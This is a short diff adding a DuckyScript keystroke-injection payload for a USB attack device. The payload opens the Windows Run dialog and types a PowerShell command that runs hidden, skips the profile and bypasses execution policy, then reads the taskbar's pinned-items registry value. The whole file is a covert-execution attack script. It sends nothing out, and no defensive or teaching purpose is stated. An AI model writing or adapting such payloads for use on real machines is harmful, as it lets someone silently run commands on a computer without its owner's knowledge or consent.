@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$k='HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Taskband';Get-ItemProperty
+STRING  $k|Select Favorites"
+ENTER
